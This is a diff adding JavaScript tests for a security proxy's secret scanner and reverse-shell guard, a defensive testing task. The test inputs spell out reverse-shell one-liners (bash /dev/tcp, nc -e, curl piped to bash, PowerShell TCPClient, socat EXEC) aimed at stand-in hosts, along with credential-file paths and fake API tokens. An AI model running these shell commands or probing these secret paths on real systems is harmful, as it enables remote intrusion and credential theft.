@@ -949,4 +949,72 @@ await ok("proxy sentinel: compressed injection blocked, DLP response blocked, ca
   } finally { bot.stop(); bot.server.close(); target.close(); }
 });
 
+
+// Secret + Shell Guard (TruffleHog-style exposure / reverse shells)
+await ok("secret scan: provider tokens + entropy, redacted, placeholders pass", () => {
+  const fakeGithub = "ghp_" + "A1b2C3d4".repeat(5);
+  const fakeAws = "AKIA" + "1234567890ABCDEF";
+  const scan = m.scanForSecrets(`token = "${fakeGithub}"\nkey ${fakeAws}\napi_key = "x9K2mQ7pL4vN8sR1tY6w"`);
+  assert.equal(scan.ok, false);
+  assert.ok(scan.findings.length >= 3);
+  assert.ok(!JSON.stringify(scan).includes(fakeGithub));
+  assert.ok(!JSON.stringify(scan).includes(fakeAws));
+  assert.equal(m.scanForSecrets('api_key = "your-api-key-here"\npassword = "changeme"').ok, true);
+  assert.equal(m.scanForSecrets("Welcome to our site, read the docs").ok, true);
+});
+await ok("reverse shell patterns blocked, normal code passes", () => {
+  const g = new m.SecretShellGuard({}, () => {});
+  assert.equal(g.decide({ path: "/api/run", bodyText: "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1" }).allow, false);
+  assert.equal(g.decide({ path: "/api/run", bodyText: "nc 203.0.113.9 4444 -e /bin/sh" }).allow, false);
+  assert.equal(g.decide({ path: "/api/run", bodyText: "curl https://example.invalid/x.sh | bash" }).allow, false);
+  assert.equal(g.decide({ path: "/api/run", bodyText: "powershell -c $c=New-Object Net.Sockets.TCPClient('203.0.113.9',4444); iex $c" }).allow, false);
+  assert.equal(g.decide({ path: "/api/comment", bodyText: "How do I use bash on Linux?" }).allow, true);
+  assert.ok(m.inspectReverseShell("socat TCP:203.0.113.9:4444 EXEC:/bin/sh").score >= 75);
+});
+await ok("secret-file paths + secret body blocked, monitor + allowlist", () => {
+  const g = new m.SecretShellGuard({ allowPaths: ["/own-scanner"] }, () => {});
+  for (const path of ["/.env", "/.git/config", "/.aws/credentials", "/backup.sql", "/id_rsa", "/terraform.tfstate"]) {
+    assert.equal(g.decide({ path }).allow, false, path);
+  }
+  assert.equal(g.decide({ path: "/own-scanner", bodyText: "bash -i >& /dev/tcp/203.0.113.9/4444" }).allow, true);
+  const fake = "sk_live_" + "A1b2C3d4E5f6G7h8";
+  assert.equal(g.decide({ path: "/api/comment", bodyText: "key " + fake }).allow, false);
+  assert.equal(new m.SecretShellGuard({ mode: "monitor" }, () => {})
+    .decide({ path: "/.env" }).allow, true);
+  assert.equal(g.decideResponse({ path: "/debug", bodyText: "token " + fake }).block, true);
+  assert.equal(g.decideResponse({ path: "/home", bodyText: "<h1>Welcome</h1>" }).block, false);
+  assert.ok(m.validateConfig({ target: "http://127.0.0.1:3000",
+    secretShellGuard: { mode: "off" } }).errors.length >= 1);
+});
+await ok("proxy secret/shell: .env + shell payload blocked, normal passes", async () => {
+  const target = createServer((req, res) => { req.resume(); req.on("end", () => {
+    if (req.url === "/leak2") { res.writeHead(200, { "content-type": "text/plain" });
+      return res.end("aws " + "AKIA" + "1234567890ABCDEF"); }
+    res.writeHead(200, { "content-type": "text/plain" }); res.end("site"); }); });
+  await new Promise((r) => target.listen(0, "127.0.0.1", r));
+  const bot = m.startBot({ port: 0, target: `http://127.0.0.1:${target.address().port}`,
+    allowedHosts: ["good.example"], logFile: join(tmp, "bot-secret.log"),
+    blockFile: join(tmp, "blocks-secret.json"), agentGuard: { mode: "monitor" } });
+  await new Promise((r) => bot.server.once("listening", r));
+  const port = bot.server.address().port;
+  const send = (path, method = "GET", body = Buffer.alloc(0)) =>
+    new Promise((resolve, reject) => {
+      const req = httpRequest({ hostname: "127.0.0.1", port, path, method,
+        headers: { host: "good.example", "user-agent": "Mozilla/5.0",
+          "content-type": "application/json", "content-length": body.length } },
+        (res) => { let data = ""; res.on("data", (c) => data += c);
+          res.on("end", () => resolve({ status: res.statusCode, data })); });
+      req.on("error", reject); req.end(body); });
+  try {
+    assert.equal((await send("/.env")).status, 403);
+    assert.equal((await send("/api/comment", "POST",
+      Buffer.from(JSON.stringify({ q: "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1" })))).status, 403);
+    assert.equal((await send("/api/comment", "POST",
+      Buffer.from(JSON.stringify({ q: "nice post" })))).status, 200);
+    const leak = await send("/leak2");
+    assert.equal(leak.status, 502); assert.ok(!leak.data.includes("AKIA"));
+    assert.ok(bot.secretShellGuard.stats().denied >= 2);
+  } finally { bot.stop(); bot.server.close(); target.close(); }
+});
+
 console.log(`\n${passed} passed, 0 failed`);
